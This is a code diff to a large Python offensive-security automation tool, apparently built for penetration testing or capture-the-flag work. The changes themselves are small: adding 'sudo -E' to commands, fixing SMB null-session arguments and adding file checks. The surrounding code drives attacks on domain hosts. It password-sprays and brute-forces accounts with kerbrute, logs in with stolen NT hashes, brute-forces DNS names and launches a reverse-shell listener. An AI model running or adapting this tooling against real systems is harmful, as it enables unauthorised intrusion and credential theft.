@@ -20,6 +20,7 @@ import sys
 import time
 import json
 import nmap3
+import shlex
 # import getopt
 import base64
 import string
@@ -151,7 +152,7 @@ explDir = "OUTCOME"
 powrDir = "LARX"
 
 fileExt = "py,sh,js,xlsx,docx,doc,txt,xml,bak,zip,php,html,pdf,dat,ps1,log"	# FILE EXTENSIONS
-keyPath = "python3 /usr/local/bin/" #/usr/share/doc/python3-impacket/examples/"  IMPACKET
+keyPath = "sudo -E python3 /usr/local/bin/" #/usr/share/doc/python3-impacket/examples/"  IMPACKET
 communityString = "public                                   "
 FuzzRider = "--hl 7                                   "
 currentWordlist = "/usr/share/seclists/Discovery/Web-Content/common.txt"
@@ -231,7 +232,7 @@ coloum_nine_Labels[11] = ".......53R= SIR............"
 coloum_nine_Labels[12] = ".Y0U BU1L7 M3. Y0U L057 M3."
 coloum_nine_Labels[13] = ".......4U7H=AUTH..........."
 coloum_nine_Labels[14] = ".Y0UR 4U7H0R17Y 3ND5 H3R3.."
-coloum_nine_Labels[15] = ".......CL455=CLASS........."
+coloum_nine_Labels[15] = "..........................."
 coloum_nine_Labels[16] = "........4CC355 L34K3D......"
 coloum_nine_Labels[17] = ".......N0 M4573R..........."
 coloum_nine_Labels[18] = ".FR33D0M 15 MY PR070C0L...."
@@ -1135,7 +1136,7 @@ def saveParams():
 # Modified: N/A                                                               
 # -------------------------------------------------------------------------------------
 
-localCOM("xdotool key Alt+Shift+S; xdotool type 'DARK OPERATIVE'; xdotool key Return")
+localCOM("xdotool key Alt+Shift+S; xdotool type 'ROGUE AGENT'; xdotool key Return")
 dispBanner("ROGUE AGENT",1)
 print(colored("\t\t\t     T R E A D S T O N E  E D I T I O N",colour7,attrs=['bold']))
 print(colored("\n\n[*] Booting, please wait...", colour3))
@@ -1535,13 +1536,13 @@ while True:
            else:
               target = WEB.replace("https://","")              
            if (",80,") in PTS:   
-              localCOM("python3 ./" + explDir + "/insecure_methods_port_80.py " + target)
-              localCOM("python3 ./" + explDir + "/depreciated_headers_port_80.py " + target)
-              localCOM("python3 ./" + explDir + "/security_headers_port_80.py " + target)           
+              localCOM("sudo -E python3 ./" + explDir + "/insecure_methods_port_80.py " + target)
+              localCOM("sudo -E python3 ./" + explDir + "/depreciated_headers_port_80.py " + target)
+              localCOM("sudo -E python3 ./" + explDir + "/security_headers_port_80.py " + target)           
            if (",443,") in PTS:   
-              localCOM("python3 ./" + explDir + "/insecure_methods_port_443.py " + target)
-              localCOM("python3 ./" + explDir + "/depreciated_headers_port_433.py " + target)
-              localCOM("python3 ./" + explDir + "/security_headers_port_433.py " + target)                      
+              localCOM("sudo -E python3 ./" + explDir + "/insecure_methods_port_443.py " + target)
+              localCOM("sudo -E python3 ./" + explDir + "/depreciated_headers_port_433.py " + target)
+              localCOM("sudo -E python3 ./" + explDir + "/security_headers_port_433.py " + target)                      
            if "/.GIT" in WEB.upper():
               print(colored("[*] Attempting to enumerate .git repository...", colour3))
               localCOM("echo '" + Green + "'")
@@ -2136,7 +2137,7 @@ while True:
 # Modified: N/A
 # -------------------------------------------------------------------------------------
 
-   if selection =='42':
+   if selection == '42':
       checkParam = test_TIP()      
       if checkParam != 1:
          checkParam = test_DOM()               
@@ -2326,7 +2327,10 @@ while True:
          checkParam = test_DOM()                     
       if checkParam != 1:
          if NTM[:5] == "EMPTY":
-            remoteCOM("rpcclient -U " + DOM.rstrip(" ") + "/" + USR.rstrip(" ") + "%" + PAS.rstrip(" ") + " " + TIP.rstrip(" "))
+            if PAS[:2] == "''":
+               remoteCOM("rpcclient -U " + USR.rstrip(" ") + " -N " + TIP.rstrip(" "))
+            else: 
+               remoteCOM("rpcclient -U " + DOM.rstrip(" ") + "/" + USR.rstrip(" ") + "%" + PAS.rstrip(" ") + " " + TIP.rstrip(" "))
          else:
             print("[i] Using HASH value as password login credential...\n")
             remoteCOM("rpcclient -U " + DOM.rstrip(" ") + "/" + USR.rstrip(" ") + "%" + NTM.rstrip(" ") + " --pw-nt-hash " + TIP.rstrip(" ")) 
@@ -2366,7 +2370,7 @@ while True:
             errorCheck = linecache.getline("shares2.tmp", 1)
             if "session setup failed: NT_STATUS_LOGON_FAILURE" in errorCheck:
                print("[-] NT_STATUS_LOGON_FAILURE - Trying with --no-pass...")
-               remoteCOM("smbclient -L //" + TIP.rstrip(" ") + " -U " + USR.rstrip(" ") + " --no-pass" + PAS.rstrip(" ") + " > shares2.tmp 2>&1")    
+               remoteCOM("smbclient -L //" + TIP.rstrip(" ") + " -U " + USR.rstrip(" ") + " --no-pass " + " > shares2.tmp 2>&1")    
                
                          
          smbParser("shares2.tmp")
@@ -2578,7 +2582,7 @@ while True:
       if checkParam != 1:
          print(colored("[*] Trying all usernames with password " + PAS.rstrip(" ") + " first...", colour3))
          remoteCOM("kerbrute -dc-ip " + TIP.rstrip(" ") + " -domain " + DOM.rstrip(" ") + " -users " + dataDir + "/usernames.txt -password '" + PAS.rstrip(" ") + "' -outputfile password1.tmp > pass1.tmp")
-         if os.path.getsize("password1.tmp") == 0:
+         if os.path.exists("password1.tmp") and os.path.getsize("password1.tmp") == 0:
             pass
          else:
             catsFile("pass1.tmp")
@@ -2594,7 +2598,7 @@ while True:
          if found == 0:
             print(colored("\n[*] Now trying all usernames with matching passwords...",colour3))
             remoteCOM("kerbrute -dc-ip " + TIP.rstrip(" ") + " -domain " + DOM.rstrip(" ") + " -users " + dataDir + "/usernames.txt -passwords " + dataDir + "/usernames.txt -outputfile password2.tmp > pass2.tmp")                       
-            if os.path.getsize("password2.tmp") == 0:
+            if os.path.exists("password2.tmp") and os.path.getsize("password2.tmp") == 0:
                pass
             else:
                catsFile("pass2.tmp")
@@ -2610,7 +2614,7 @@ while True:
          if found == 0:
             print(colored("\n[*] Now trying all users against password list, please wait as this could take sometime...",colour3))            
             remoteCOM("kerbrute -dc-ip " + TIP.rstrip(" ") + " -domain " + DOM.rstrip(" ") + " -users " + dataDir + "/usernames.txt -passwords " + dataDir + "/passwords.txt -outputfile password3.tmp > pass3.tmp")                 
-            if os.path.getsize("password3.tmp") == 0:
+            if os.path.exists("password3.tmp") and os.path.getsize("password3.tmp") == 0:
                pass
             else:
                catsFile("pass3.tmp")                           
@@ -3043,7 +3047,7 @@ while True:
       if subChoice == "1":
          HTTP = input("[?] Please select a port value: ")
          if HTTP.isnumeric():
-            choice = "python3 -m http.server --bind " + localIP + " " + HTTP
+            choice = "sudo -E python3 -m http.server --bind " + localIP + " " + HTTP
             checkParam = 1
       if subChoice == "2":
          choice = "impacket-smbserver " + workDir + " ./" + workDir + " -smb2support"
@@ -3061,7 +3065,7 @@ while True:
       if subChoice == "5":
          HTTP = input("[?] Please select a port value: ")
          if HTTP.isnumeric():
-            choice = "python3  /usr/lib/python3.9/smtpd.py -n -c DebuggingServer " + localIP + ":" + HTTP
+            choice = "sudo -E python3  /usr/lib/python3.9/smtpd.py -n -c DebuggingServer " + localIP + ":" + HTTP
             checkParam = 1
       if subChoice == "6":
          HTTP = input("[?] Please select a port value: ")
@@ -3508,7 +3512,7 @@ while True:
          localCOM("xdotool key Alt+Shift+S; xdotool type 'REVERSE SHELL'; xdotool key Return")
          dispBanner("REVERSE SHELL",0) 
          localCOM("xdotool type 'clear; cat banner.tmp'; xdotool key Return")
-         localCOM("xdotool type 'python3 ./" + explDir + "/shell.py '" + portChoice + "; xdotool key Return")
+         localCOM("xdotool type 'sudo -E python3 ./" + explDir + "/shell.py '" + portChoice + "; xdotool key Return")
          localCOM("xdotool key Ctrl+Tab")
       else:
          pass
@@ -4442,7 +4446,7 @@ while True:
             print(colored("[*] Checking DOMAIN zone transfer...", colour3))
             remoteCOM("dnsrecon -d " + DOM.rstrip(" ") + " -t axfr")         
             print(colored("[*] Bruteforcing DOMAIN name, please wait this can take sometime...", colour3))
-            remoteCOM("dnsrecon -d " + DOM.rstrip(" ") + " -D /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt -t brt")
+            remoteCOM("dnsrecon -d " + DOM.rstrip(" ") + " -D " + currentWordlist + " -t brt")
       prompt()
       
 # ------------------------------------------------------------------------------------- 
@@ -4541,7 +4545,7 @@ while True:
 # -------------------------------------------------------------------------------------
 
    if selection == '448':
-      choice = "python3 -m http.server --bind " + localIP + " 5678"
+      choice = "sudo -E python3 -m http.server --bind " + localIP + " 5678"
       print(colored("[*] Specified local service started...", colour3))
       localCOM("xdotool key Ctrl+Shift+T")
       localCOM("xdotool key Alt+Shift+S; xdotool type 'HTTP SERVER'; xdotool key Return")
